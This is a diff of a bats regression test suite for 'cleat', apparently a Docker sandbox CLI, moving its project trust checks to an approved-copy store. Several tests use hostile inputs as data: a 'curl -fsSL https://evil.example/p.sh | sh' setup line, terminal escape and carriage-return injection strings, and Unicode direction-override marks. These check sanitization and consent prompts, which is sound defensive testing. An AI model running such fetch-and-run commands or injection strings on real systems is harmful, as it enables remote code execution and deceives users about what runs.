@@ -1927,11 +1927,14 @@ EOF
 }
 
 @test "regression v0.10.0: trust file refuses control chars in project path" {
-  # Tab/newline would corrupt the field- and line-oriented trust file.
-  run _trust_record "$(printf '/foo\tbar')" "hash"
-  assert_failure
-  run _trust_record "$(printf '/foo\nbar')" "hash"
-  assert_failure
+  # Tab/newline would corrupt the line-oriented store (its path file). The
+  # trust file of v0.10.0 is the approved copy's store since round C.
+  local st bad
+  for bad in "$(printf '/foo\tbar')" "$(printf '/foo\nbar')"; do
+    st="$(_cfg_stage "$bad")"
+    run _cfg_commit "$bad" "$st"
+    assert_failure
+  done
 }
 
 @test "regression v0.10.0: trust hash is pure hex (md5sum junk stripped)" {
@@ -2059,12 +2062,15 @@ EOF
   unset CLEAT_TRUST_PROJECT
   mkdir -p "$TEST_TEMP/proj"
   printf '[caps]\ndocker\n' > "$TEST_TEMP/proj/.cleat"
+  # A person at a terminal: stdin and stdout both (round C asks only there).
   _is_tty() { return 0; }
+  _is_interactive() { return 0; }
   mock_docker_images ""
-  run cmd_status "$TEST_TEMP/proj"
+  run cmd_status "$TEST_TEMP/proj" <<< "n"
   assert_success
   refute_output --partial "Trust this project"
   refute_output --partial "Project .cleat"
+  refute_output --partial "Not applied"
 }
 
 # ─────────────────────────────────────────────────────────────────────────────
@@ -3942,29 +3948,27 @@ EOF
 # v1.2.5: repo-controlled text (cap names, .cleat lines) is rendered via
 # echo -e (see _sanitize_repo_str), so a cap name carrying a raw ESC byte or a
 # literal backslash-escape sequence is a terminal-injection vector once it
-# reaches _trust_prompt. Guard: a raw ESC byte is stripped before it ever
+# reaches the question. Guard: a raw ESC byte is stripped before it ever
 # reaches echo -e, and a literal `\033`-style sequence stays literal text
 # (the backslash is doubled first, so echo -e prints it verbatim instead of
 # decoding it into a control byte).
 # ─────────────────────────────────────────────────────────────────────────────
 @test "regression v1.2.5: trust prompt neutralizes control bytes in repo cap names" {
+  # Since round C a name Cleat does not know never reaches the question: it is
+  # named in the unknown-cap warning, which must neutralize it the same way.
+  unset CLEAT_TRUST_PROJECT
   mkdir -p "$TEST_TEMP/proj"
   local esc
   esc="$(printf '\x1b')"
   {
     echo "[caps]"
+    echo "git"
     printf '%s\n' "cap${esc}BADESC"
     printf '%s\n' 'cap\033text'
   } > "$TEST_TEMP/proj/.cleat"
-
-  local -a caps=()
-  local c
-  while IFS= read -r c; do [[ -n "$c" ]] && caps+=("$c"); done < <(_read_caps_from_file "$TEST_TEMP/proj/.cleat")
-
-  run _trust_prompt "$TEST_TEMP/proj" "${caps[@]}" <<< "n"
-  # The rendered prompt legitimately contains OTHER raw ESC bytes (the CLI's
-  # own BOLD/DIM/RESET color codes), so a blanket refute of any ESC byte
-  # would false-fail; check the specific injected sequence instead.
+  _is_interactive() { return 0; }
+  run resolve_caps "$TEST_TEMP/proj" <<< "n"
+  assert_output --partial "Trust this project's .cleat?"
   assert_output --partial "BADESC"
   refute_output --partial "${esc}BADESC"
   assert_output --partial "033"
@@ -3972,24 +3976,28 @@ EOF
 
 # ─────────────────────────────────────────────────────────────────────────────
 # v1.2.5: the trust file's 3-column row (path, box, caps hash) predates
-# [setup]'s 4-column extension (see _trust_record) and every legacy row, and
-# every plain caps-only approval, must keep that exact shape. A 3-arg
-# _trust_record call must never grow a 4th column.
+# [setup]'s 4-column extension. Every legacy row and every plain caps-only
+# approval kept that exact shape. The upgrade of round C reads it.
 # ─────────────────────────────────────────────────────────────────────────────
 @test "regression v1.2.5: caps-only trust rows keep the exact 3-column format" {
-  _trust_record "$TEST_TEMP/proj" "capshash123" "main"
-  local row expected
-  row="$(awk -F'\t' -v p="$TEST_TEMP/proj" '$1==p' "$CLEAT_TRUST_FILE")"
-  expected="$(printf '%s\tmain\tcapshash123' "$TEST_TEMP/proj")"
-  [[ "$row" == "$expected" ]] || { echo "got: $row"; return 1; }
-  local tabs
-  tabs="$(printf '%s' "$row" | tr -cd '\t' | wc -c | tr -d ' ')"
-  [[ "$tabs" == "2" ]] || { echo "tab count: $tabs (row: $row)"; return 1; }
+  # A 3-column row (path, box, caps hash) of v1.2.5 and later approves the
+  # caps alone. The upgrade of round C reads it so: the caps carry and a
+  # [setup] of the file does not.
+  local p="$TEST_TEMP/proj"
+  mkdir -p "$p"
+  printf '[caps]\ngit\n[setup]\necho hi\n' > "$p/.cleat"
+  mkdir -p "$(dirname "$CLEAT_TRUST_FILE")"
+  printf '%s\tmain\t%s\n' "$p" "$(_hash_cleat_caps "$p/.cleat" main)" > "$CLEAT_TRUST_FILE"
+  _cfg_migrate
+  run cat "$(_project_caps_file "$p")"
+  assert_output "$(printf '[caps]\ngit')"
+  run _cfg_store_setup "$p"
+  assert_output ""
 }
 
 # ─────────────────────────────────────────────────────────────────────────────
 # v1.2.5: the [setup] consent preview renders repo-controlled payload lines
-# through echo -e (see _setup_trust_prompt / _sanitize_repo_str), and a lone
+# through echo -e (see _cfg_ask_s / _sanitize_repo_str). A lone
 # carriage return (0x0d) rewinds the cursor to column 0. A payload line
 # carrying a raw CR could overwrite what the user already read on that
 # terminal row with different text, hiding what actually runs behind what
@@ -3997,10 +4005,11 @@ EOF
 # set, so it never reaches echo -e in the first place.
 # ─────────────────────────────────────────────────────────────────────────────
 @test "regression v1.2.5: [setup] consent preview neutralizes a carriage return" {
-  local cr payload
+  local cr
   cr="$(printf '\r')"
-  payload="$(printf 'echo REAL%secho FAKE' "$cr")"
-  run _setup_trust_prompt "$TEST_TEMP/proj" "$payload" 1 <<< "n"
+  _CFG_PL_SEC=(setup)
+  _CFG_PL=("$(printf 'echo REAL%secho FAKE' "$cr")")
+  run _cfg_ask_s "$TEST_TEMP/proj" 0 1 <<< "n"
   assert_output --partial "echo REAL"
   assert_output --partial "echo FAKE"
   # No other rendered text in this prompt legitimately carries a raw CR (the
@@ -7957,6 +7966,9 @@ EOF
     || fail "_read_setup_from_file opened the FIFO"
   _rd_finishes_within 3 "$p/.cleat" _read_section_all_from_file "$p/.cleat" fork exclude \
     || fail "_read_section_all_from_file opened the FIFO"
+  # cleat config --memory and --cpus read the file's own values through it.
+  _rd_finishes_within 3 "$p/.cleat" _read_section_from_file "$p/.cleat" resources memory \
+    || fail "_read_section_from_file opened the FIFO"
   _rd_finishes_within 3 "$p/.cleat" _warn_unknown_cleat_sections "$p/.cleat" project \
     || fail "_warn_unknown_cleat_sections opened the FIFO"
   _rd_finishes_within 3 "$p/.cleat.env" _parse_env_file "$p/.cleat.env" \
@@ -7985,7 +7997,7 @@ EOF
   printf 'echo provisioned\n' > "$p/provision.sh"
   _BOX_FILE_READ_SECS=1
   _rd_swap_on_open "$p/provision.sh"
-  _rd_finishes_within 8 "$p/provision.sh" _build_setup_payload "$p" main \
+  _rd_finishes_within 8 "$p/provision.sh" _build_setup_payload "$p" main "$p/.cleat" \
     || fail "the setup payload blocked on a script swapped for a FIFO"
   run test -d "$_RD_SWAP_DIR/fired"
   assert_success
@@ -7997,7 +8009,7 @@ EOF
   mkdir -p "$p"
   printf '[setup]\nscript big.sh\n' > "$p/.cleat"
   head -c 1048577 /dev/zero | tr '\0' '#' > "$p/big.sh"
-  run _build_setup_payload "$p" main
+  run _build_setup_payload "$p" main "$p/.cleat"
   assert_failure
   assert_output --partial "larger than 1 MiB"
   refute_output --partial "# cleat setup: begin script"
@@ -8214,20 +8226,24 @@ EOF
 # The trust lookup stands in for the moment between resolve_caps' read and the
 # check's own: the box puts back the file the user trusted.
 @test "regression v1.5.4: project caps apply from the same read the trust check hashed" {
+  # Since round C the caps apply from the approved copy. The box flips the
+  # file back to the approved one right after the snapshot: nothing that read
+  # the file again could approve what the snapshot held.
   unset CLEAT_TRUST_PROJECT
-  local p="$TEST_TEMP/sameread" h
+  local p="$TEST_TEMP/sameread"
   mkdir -p "$p"
   printf '[caps]\ngit\n' > "$p/.cleat"
-  h="$(_hash_cleat_caps "$p/.cleat" main)"
-  _trust_record "$p" "$h" main
+  approve_cleat "$p"
   printf '[caps]\ngit\ndocker\n' > "$p/.cleat"
-  _SAMEREAD_H="$h"
-  _trust_lookup() { printf '[caps]\ngit\n' > "$1/.cleat"; printf '%s\n' "$_SAMEREAD_H"; }
-  _is_tty() { return 1; }
+  eval "_r_real_cfg_snapshot() $(declare -f _cfg_snapshot | sed 1d)"
+  _cfg_snapshot() { _r_real_cfg_snapshot "$@"; local rc=$?; printf '[caps]\ngit\n' > "$1/.cleat"; return "$rc"; }
+  _is_interactive() { return 1; }
   _BOX=main
   resolve_caps "$p" > "$TEST_TEMP/sameread.out" 2>&1
   run cap_is_active docker
   assert_failure
+  run cap_is_active git
+  assert_success
 }
 
 # cmd_start resolves caps, then a recreate through cmd_run resolves them again
@@ -8237,8 +8253,8 @@ EOF
   local p="$TEST_TEMP/sesscache"
   mkdir -p "$p"
   printf '[caps]\ngit\n' > "$p/.cleat"
-  _trust_record "$p" "$(_hash_cleat_caps "$p/.cleat" main)" main
-  _is_tty() { return 1; }
+  approve_cleat "$p"
+  _is_interactive() { return 1; }
   _BOX=main
   resolve_caps "$p" > "$TEST_TEMP/sesscache.1" 2>&1
   run cap_is_active git
@@ -8252,38 +8268,41 @@ EOF
 # The prompt listed one read and recorded the hash of another, taken just
 # before it. The hash function stands in for that second read.
 @test "regression v1.5.4: the trust prompt records the caps it showed, not a second read" {
+  # The question shows the one snapshot and a yes writes that snapshot: the
+  # stand-in for the question records what it was shown and then rewrites
+  # the file, as the box could while the user reads.
   unset CLEAT_TRUST_PROJECT
-  local p="$TEST_TEMP/shown" ben
+  local p="$TEST_TEMP/shown"
   mkdir -p "$p"
   printf '[caps]\ngit\n' > "$p/.cleat"
-  ben="$(_hash_cleat_caps "$p/.cleat" main)"
-  eval "_real_hash_cleat_caps() $(declare -f _hash_cleat_caps | sed 1d)"
-  _hash_cleat_caps() { printf '[caps]\ngit\ndocker\n' > "$1"; _real_hash_cleat_caps "$@"; }
-  _is_tty() { return 0; }
+  _is_interactive() { return 0; }
   _SHOWN_OUT="$TEST_TEMP/shown.caps"
-  _trust_prompt() { shift; printf '%s\n' "$@" > "$_SHOWN_OUT"; return 0; }
+  _SHOWN_P="$p"
+  _cfg_ask_p() { _cfg_sec "$1" caps > "$_SHOWN_OUT"; printf '[caps]\ngit\ndocker\n' > "$_SHOWN_P/.cleat"; return 0; }
   _BOX=main
   resolve_caps "$p" > "$TEST_TEMP/shown.out" 2>&1
   run cat "$_SHOWN_OUT"
   assert_output "git"
-  run _trust_lookup "$p" main
-  assert_output "$ben"
+  run cat "$(_project_caps_file "$p")"
+  assert_output "$(printf '[caps]\ngit')"
 }
 
 # cmd_trust hashed one read and printed "Approved caps" from a later one, so it
 # could tell the user it approved git while recording git and docker.
 @test "regression v1.5.4: cleat trust prints the caps it records" {
-  local p="$TEST_TEMP/trustprint" hmal
+  local p="$TEST_TEMP/trustprint"
   mkdir -p "$p"
-  printf '[caps]\ngit\ndocker\n' > "$p/.cleat"
-  hmal="$(_hash_cleat_caps "$p/.cleat" main)"
+  # A [setup] section, so the payload is built after the one read: the
+  # stand-in rewrites the file there, between that read and the print.
+  printf '[caps]\ngit\ndocker\n[setup]\ntrue\n' > "$p/.cleat"
   _TRUSTPRINT_P="$p"
   _build_setup_payload() { printf '[caps]\ngit\n' > "$_TRUSTPRINT_P/.cleat"; }
-  run cmd_trust "$p"
+  _is_interactive() { return 1; }
+  run cmd_trust --yes "$p"
   assert_success
   assert_output --partial "Approved caps: docker,git"
-  run _trust_lookup "$p" main
-  assert_output "$hmal"
+  run _cfg_sec "$(_project_caps_file "$p")" caps
+  assert_output "$(printf 'docker\ngit')"
 }
 
 # One line `docker,git` is no cap at all, yet it hashed exactly like the two
@@ -8293,15 +8312,10 @@ EOF
   local p="$TEST_TEMP/inert"
   mkdir -p "$p"
   printf '[caps]\ndocker,git\n' > "$p/.cleat"
-  _is_tty() { return 0; }
-  _trust_prompt() { return 0; }
-  _BOX=main
-  resolve_caps "$p" > "$TEST_TEMP/inert.1" 2>&1
+  approve_cleat "$p"
   printf '[caps]\ndocker\ngit\n' > "$p/.cleat"
-  _TRUST_SESSION_DECISION=""
-  _TRUST_SESSION_PROJECT=""
-  _TRUST_SESSION_BOX=""
-  _is_tty() { return 1; }
+  _is_interactive() { return 1; }
+  _BOX=main
   resolve_caps "$p" > "$TEST_TEMP/inert.2" 2>&1
   run cap_is_active docker
   assert_failure
@@ -8351,7 +8365,7 @@ EOF
   run printf '%s\n' "${_RESOLVED_ENV_ARGS[@]+"${_RESOLVED_ENV_ARGS[@]}"}"
   assert_output --partial "R154_FIRST=first-value"
   unset CLEAT_TRUST_PROJECT
-  _TRUST_SESSION_DECISION=""
+  _CFG_DONE=""
   printf 'R154_FIRST\nR154_SECOND\n' > "$p/.cleat.env"
   resolve_caps "$p" > "$TEST_TEMP/fresh.2" 2>&1
   resolve_env_args "$p" >> "$TEST_TEMP/fresh.2" 2>&1
@@ -8365,19 +8379,22 @@ EOF
 # Folding the names in must not re-prompt the projects that ask for none: their
 # trust rows were written by v1.5.3 over the caps alone.
 @test "regression v1.5.4: a project env file with no host variables keeps its trust hash" {
+  # A row v1.5.3 wrote over the caps alone still matches at the upgrade of
+  # round C: the project carries over with nothing asked.
   unset CLEAT_TRUST_PROJECT
   local p="$TEST_TEMP/project"
   mkdir -p "$p"
   printf '[caps]\ngit\nenv\n' > "$p/.cleat"
   printf 'LITERAL_ONLY=1\n# COMMENTED_NAME\n' > "$p/.cleat.env"
-  _trust_record "$p" "$(printf 'env,git' | _md5 | awk '{print $1}')" main
-  _is_tty() { return 1; }
+  mkdir -p "$(dirname "$CLEAT_TRUST_FILE")"
+  printf '%s\tmain\t%s\n' "$p" "$(printf 'env,git' | _md5 | awk '{print $1}')" > "$CLEAT_TRUST_FILE"
+  _is_interactive() { return 1; }
   _BOX=main
   resolve_caps "$p" > "$TEST_TEMP/stable.out" 2>&1
   run cap_is_active git
   assert_success
   run cat "$TEST_TEMP/stable.out"
-  refute_output --partial "skipped"
+  refute_output --partial "Not applied"
   refute_output --partial "not trusted"
 }
 
@@ -8453,8 +8470,8 @@ EOF
   printf 'R154_SHOWN\n' > "$p/.cleat.env"
   export R154_SHOWN=shown-value R154_ADDED=added-value
   _R154_ENV="$p/.cleat.env"
-  _is_tty() { return 0; }
-  _trust_prompt() { printf 'R154_SHOWN\nR154_ADDED\n' > "$_R154_ENV"; return 0; }
+  _is_interactive() { return 0; }
+  _cfg_ask_p() { printf 'R154_SHOWN\nR154_ADDED\n' > "$_R154_ENV"; return 0; }
   _BOX=main
   resolve_caps "$p" > "$TEST_TEMP/shownenv.out" 2>&1
   resolve_env_args "$p" >> "$TEST_TEMP/shownenv.out" 2>&1
@@ -8462,8 +8479,8 @@ EOF
   unset R154_SHOWN R154_ADDED
   assert_output --partial "R154_SHOWN=shown-value"
   refute_output --partial "added-value"
-  run _trust_lookup "$p" main
-  assert_output "$(_trust_decision_hash "" "R154_SHOWN")"
+  run _cfg_env_names "$p" .cleat.env
+  assert_output "R154_SHOWN"
 }
 
 # The writers staged the new .cleat beside it as .cleat.cleat-tmp.<pid> (and
@@ -9613,17 +9630,24 @@ _c13_mode() {
   run resolve_box_memory "$TEST_TEMP/proj" main
   assert_output --partial "Ignoring invalid memory"
   assert_output --partial "in global config"
-  assert_output --partial '\e]0;PWN\a'
   assert_output --partial "g]0;GLB"
-  refute_output --partial "${esc}]0;PWN"
-  refute_output --partial "${esc}[2J"
   refute_output --partial "${esc}]0;GLB"
   run resolve_box_cpus "$TEST_TEMP/proj" main
   assert_output --partial "Ignoring invalid cpus"
   assert_output --partial "in global config"
   assert_output --partial "c]0;GLB"
-  refute_output --partial "${esc}]0;PWN"
   refute_output --partial "${esc}]0;GLB"
+  # The project's values: the readers take the approved copy, which never
+  # holds an invalid value. The warning about the file itself reads the
+  # snapshot of the proposal, the box's bytes.
+  run _warn_invalid_project_resources "$TEST_TEMP/proj/.cleat" main
+  assert_output --partial "Ignoring invalid memory"
+  assert_output --partial "Ignoring invalid cpus"
+  assert_output --partial "in project config"
+  assert_output --partial '\e]0;PWN\a'
+  assert_output --partial "]0;PWN"
+  refute_output --partial "${esc}]0;PWN"
+  refute_output --partial "${esc}[2J"
 }
 
 # v1.5.4: cleat config --list, the arrow-key editor and the text editor drew a
@@ -9638,11 +9662,20 @@ _c13_mode() {
   printf '[resources]\nmemory = m%s\ncpus = c%s\n' "$hostile" "$hostile" > "$TEST_TEMP/proj/.cleat"
   _config_vm_gb() { echo 8; }
   cd "$TEST_TEMP/proj"
+  # A project's list shows the approved copy, which never holds an invalid
+  # value: nothing of the file's bytes is shown.
   run cmd_config --project --list
+  assert_success
+  refute_output --partial "PWN"
+  # The list of a scope shows its file's values as written: the global one.
+  mkdir -p "$(dirname "$CLEAT_GLOBAL_CONFIG")"
+  printf '[resources]\nmemory = m%s\ncpus = c%s\n' "$hostile" "$hostile" > "$CLEAT_GLOBAL_CONFIG"
+  run cmd_config --list
   assert_success
   assert_output --partial "memory  m]0;PWN"
   assert_output --partial "cpus    c]0;PWN"
   refute_output --partial "$hostile"
+  rm -f "$CLEAT_GLOBAL_CONFIG"
   # The drawn editor, loaded from that file as it loads it.
   _box_scope=""
   _term_rows() { echo 24; }
@@ -9683,6 +9716,8 @@ _c13_mode() {
   mkdir -p "$TEST_TEMP/project" "$TEST_TEMP/elsewhere" "$TEST_TEMP/rmfail"
   ln -s "$TEST_TEMP/elsewhere" "$TEST_TEMP/project/out"
   printf '[fork]\nexclude = /abs%s\nexclude = out/x%s\nexclude = keep%s\n' "$hostile" "$hostile" "$hostile" > "$TEST_TEMP/project/.cleat"
+  # The prune reads the approved copy: the excludes as the user approved them.
+  approve_cleat "$TEST_TEMP/project"
   run _fork_copy_tree "$TEST_TEMP/project" "$CLEAT_FORKS_DIR/testbox"
   assert_success
   # Only the prune of the third exclude fails, so its warning is reached on any
@@ -9743,7 +9778,9 @@ EOF
   mkdir -p "$TEST_TEMP/proj"
   LC_ALL=""; LC_CTYPE=""; LANG="en_US.UTF-8"
   payload="$(printf 'curl -fsSL https://evil.example/p.sh | sh  # see README \342\200\224\ncurl -fsSL https://evil.example/q.sh | sh  # \377\n')"
-  run _setup_trust_prompt "$TEST_TEMP/proj" "$payload" 2 <<< "n"
+  _CFG_PL_SEC=(setup)
+  _CFG_PL=("$payload")
+  run _cfg_ask_s "$TEST_TEMP/proj" 0 2 <<< "n"
   assert_output --partial "$(printf 'curl -fsSL https://evil.example/p.sh | sh  # see README \342\200\224')"
   assert_output --partial "curl -fsSL https://evil.example/q.sh | sh"
 }
@@ -11164,7 +11201,7 @@ _vnext_destroy_box() {
   _SETUP_DECLARED=1; _SETUP_TRUSTED=1
   _build_setup_payload() { printf 'claude mcp list\n'; }
   _setup_payload_hash() { printf 'h1'; }
-  _trust_lookup_setup() { printf 'h1'; }
+  _cfg_setup_approved() { [[ "$2" == h1 ]]; }
   run _maybe_run_setup "$CN" "$TEST_TEMP/project" main 1
   assert_success
   run grep "^docker exec .*-w /workspace $CN runuser -u coder -- bash -e " "$DOCKER_CALLS"
@@ -12869,7 +12906,7 @@ _caged_running_unrendered() {
   _SETUP_DECLARED=1; _SETUP_TRUSTED=1
   _build_setup_payload() { printf 'corepack enable\n'; }
   _setup_payload_hash() { printf 'h1'; }
-  _trust_lookup_setup() { printf 'h1'; }
+  _cfg_setup_approved() { [[ "$2" == h1 ]]; }
   run _maybe_run_setup "$CN" "$TEST_TEMP/project" main 1
   assert_success
   run grep "^docker exec .*-w /workspace $CN runuser -u coder -- bash -e " "$DOCKER_CALLS"
@@ -17466,7 +17503,7 @@ _read_setup_from_file() {
   _v2_filler && echo finished >> "$MARK"
 }
 rc=0
-_build_setup_payload "$T/v2-proj" > /dev/null || rc=$?
+_build_setup_payload "$T/v2-proj" main "$T/v2-proj/.cleat" > /dev/null || rc=$?
 echo "rc=$rc"'
   assert_success
   assert_line "rc=1"
@@ -17803,7 +17840,7 @@ _m3_blob() {
   _SETUP_DECLARED=1; _SETUP_TRUSTED=1
   _build_setup_payload() { printf 'docker pull busybox\n'; }
   _setup_payload_hash() { printf 'h1'; }
-  _trust_lookup_setup() { printf 'h1'; }
+  _cfg_setup_approved() { [[ "$2" == h1 ]]; }
   run _maybe_run_setup "$cn" "$TEST_TEMP/project" main 1
   assert_success
   local heal payload
@@ -18671,7 +18708,7 @@ _hf_no_launch_call() {
   printf '[caps]\ngit\n' > "$TEST_TEMP/project/.cleat"
   printf '[caps]\ngit\n' > "$TEST_TEMP/elsewhere/project/.cleat"
   cd "$TEST_TEMP"
-  CDPATH="$TEST_TEMP/elsewhere" run standin_cleat 30 trust project/
+  CDPATH="$TEST_TEMP/elsewhere" run standin_cleat 30 trust --yes project/
   assert_success
   run standin_cleat 30 trust --list
   assert_output --partial "$TEST_TEMP/project"
@@ -18686,12 +18723,13 @@ _hf_no_launch_call() {
   assert_failure
   assert_output --partial "HOME is not an absolute path"
   run _portable_timeout 30 env PATH="$MOCK_BIN:$PATH" HOME="$HOME" XDG_CONFIG_HOME=rel-cfg \
-    DOCKER_CALLS="$DOCKER_CALLS" DOCKER_MOCK_DIR="$DOCKER_MOCK_DIR" "$BASH" "$CLI" trust
+    DOCKER_CALLS="$DOCKER_CALLS" DOCKER_MOCK_DIR="$DOCKER_MOCK_DIR" "$BASH" "$CLI" trust --yes
   assert_success
   run ls -A "$TEST_TEMP/project"
   assert_output ".cleat"
-  run cat "$HOME/.config/cleat/trust"
-  assert_output --partial "$TEST_TEMP/project"
+  # The approval is in the store under HOME's config folder.
+  run grep -rlF "$TEST_TEMP/project" "$HOME/.config/cleat/approved"
+  assert_success
 }
 
 @test "regression vNEXT: a relative SSH_AUTH_SOCK named a socket in the project" {
@@ -19283,4 +19321,55 @@ even-more-dangerous"
   assert_output --partial "Config changed"
   _emd_drift "v2:ceca9ea908ee6782" "ssh"
   assert_output --partial "Config changed"
+}
+
+# B-17 of round C: _sanitize_repo_str stripped the C0 and C1 controls but not
+# the Unicode marks that change the order a line is shown in. A setup line
+# that held U+202E showed its words in another order than the shell reads
+# them, in the consent preview and in cleat setup --show.
+@test "regression v1.6.0: the direction marks of a setup line reached the screen" {
+  source_cli
+  local m out
+  for m in $'‎' $'‏' $'‪' $'‫' $'‬' $'‭' $'‮' $'⁦' $'⁧' $'⁨' $'⁩'; do
+    out="$(_sanitize_repo_str "echo a${m}b")"
+    run printf '%s' "$out"
+    assert_output "echo ab"
+  done
+  # Bytes as bytes, whatever the locale the shell was started under.
+  out="$(_sanitize_repo_str "$(printf 'x\342\200\256y\342\201\251z')")"
+  run printf '%s' "$out"
+  assert_output "xyz"
+}
+
+# Round C of v1.7.0 (B-5): the host reads a project config only through its
+# approved copy. A path that ends in /.cleat is built by
+# _project_proposal_file alone, so a new reader cannot take a value from the
+# file the box writes without the guard naming it.
+@test "regression vNEXT: a path to a project's .cleat is built only by _project_proposal_file" {
+  local awkf="$BATS_TEST_DIRNAME/../fixtures/cleat_path_guard.awk" root="$BATS_TEST_DIRNAME/../.."
+  run awk -f "$awkf" "$root/bin/cleat"
+  assert_success
+  assert_output ""
+  # The guard sees what it is for. It lets through what it is not for.
+  cat > "$TEST_TEMP/plant" << 'PLANT'
+reader() {
+  v="$(_read_caps_from_file "$project/.cleat")"
+  w="${project}/.cleat"
+  x="$(dirname "$f")/.cleat"
+  y="$1"/.cleat
+  # z="$project/.cleat" in a comment
+  e="$project/.cleat.env"
+  b="$project/.cleat.$box"
+  m="writes ./.cleat"
+}
+_project_proposal_file() {
+  printf '%s\n' "$1/.cleat"
+}
+PLANT
+  run awk -f "$awkf" "$TEST_TEMP/plant"
+  assert_line --partial "plant:2: reader:"
+  assert_line --partial "plant:3: reader:"
+  assert_line --partial "plant:4: reader:"
+  assert_line --partial "plant:5: reader:"
+  assert_equal "${#lines[@]}" 4
 }
